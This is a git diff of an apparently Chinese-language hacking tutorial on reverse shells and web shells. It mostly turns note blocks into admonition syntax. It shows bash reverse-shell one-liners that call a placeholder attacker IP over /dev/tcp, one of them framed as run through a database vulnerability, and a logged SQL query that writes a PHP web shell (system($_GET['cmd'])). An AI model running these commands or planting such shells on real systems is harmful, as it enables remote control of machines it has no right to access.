@@ -44,15 +44,14 @@ bash -i >& /dev/tcp/< 攻击者 IP>/< 端口 > 0>&1
 - `<&1`: 把标准输入重定向到标准输出，其他写法 `0>&1`
 
 
-{% note primary %}
-什么？你要问我都能连接到靶机执行指令了还要什么 nc？哼哼，黑客通常是使用各种漏洞连接到靶机，使用 nc 只是为了更方便的执行系统指令。
-
-比如利用数据库漏洞执行 nc 反弹 bash
-
-```shell
-system bash -c 'bash -i &> /dev/tcp/{外部机器 IP}/{端口} <&1'
-```
-{% endnote %}
+> [!IMPORTANT]
+> 什么？你要问我都能连接到靶机执行指令了还要什么 nc？哼哼，黑客通常是使用各种漏洞连接到靶机，使用 nc 只是为了更方便的执行系统指令。
+>
+> 比如利用数据库漏洞执行 nc 反弹 bash
+>
+> ```shell
+> system bash -c 'bash -i &> /dev/tcp/{外部机器 IP}/{端口} <&1'
+> ```
 
 ## Web Shell
 
@@ -132,9 +131,8 @@ Time                Id Command  Argument
 210429 17:29:36      3 Query    select "<?php @system ($_GET ['cmd']);?>"
 ```
 
-{% note danger %}
-如果数据库用户权限被严格管控了 IO，那么将无法实现上述步骤，比如在 Linux 里面，httpd 的用户是 http，mariadb 的用户是 mysql，默认情况下，mysql 无法写入，httpd 无法读取
-{% endnote %}
+> [!CAUTION]
+> 如果数据库用户权限被严格管控了 IO，那么将无法实现上述步骤，比如在 Linux 里面，httpd 的用户是 http，mariadb 的用户是 mysql，默认情况下，mysql 无法写入，httpd 无法读取
 
 ## 总结
 
